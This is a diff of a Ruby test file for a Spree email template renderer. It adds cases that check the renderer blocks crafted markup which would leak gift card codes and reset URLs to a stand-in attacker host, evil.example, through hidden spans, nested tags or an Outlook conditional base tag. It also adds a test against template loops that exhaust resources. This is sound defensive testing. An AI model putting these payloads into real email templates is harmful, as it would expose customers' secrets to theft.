@@ -231,6 +231,14 @@ describe Spree::Emails::Renderer do
         '<mj-raw><style>div { all: unset }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
       'a link on a page with a base address only Outlook reads' =>
         '<mj-raw><!--[if mso]><base href="https://evil.example/"><![endif]--><a href="{{ gift_card.code }}">Use</a></mj-raw>',
+      'text joined to another address across 8 tags around it' =>
+        "https://evil.example/r?u=<span style=\"display:none;display:inline\">#{'<b>' * 8}{{ gift_card.code }}#{'</b>' * 8}</span>",
+      'text joined to another address across 20 tags around it' =>
+        "https://evil.example/r?u=<span style=\"display:none;display:inline\">#{'<b>' * 20}{{ gift_card.code }}#{'</b>' * 20}</span>",
+      'text joined to a host name across 20 tags around it' =>
+        "https://<span style=\"display:none;display:inline\">#{'<b>' * 20}{{ gift_card.code }}#{'</b>' * 20}</span>.evil.example",
+      'a link on a page with a base address in an always-true Outlook condition' =>
+        '<mj-raw><!--[IF !false]><base href="https://evil.example/"><![endif]--><a href="{{ gift_card.code }}">Use</a></mj-raw>',
       'a title in the body' => 'https://evil.example/r?u=<title>{{ reset_url }}</title>',
       'a page whose stylesheet runs blocks inline' =>
         '<mj-raw><style>div { display: inline }</style>https://evil.example/r?u=<div>{{ gift_card.code }}</div></mj-raw>',
@@ -344,6 +352,11 @@ describe Spree::Emails::Renderer do
       write('spree/shared/_busy.liquid', '{% for i in (1..10000) %}{% for j in (1..4) %}{% endfor %}{% endfor %}')
 
       expect { render(section("{% for k in (1..12) %}{% render 'spree/shared/busy' %}{% endfor %}")) }.
+        to raise_error(Liquid::MemoryError)
+    end
+
+    it 'charges each translation, date or money lookup a fixed cost' do
+      expect { render(section("{% for i in (1..9000) %}{{ '2026-01-01' | date: 'short' | size }}{% endfor %}")) }.
         to raise_error(Liquid::MemoryError)
     end
 
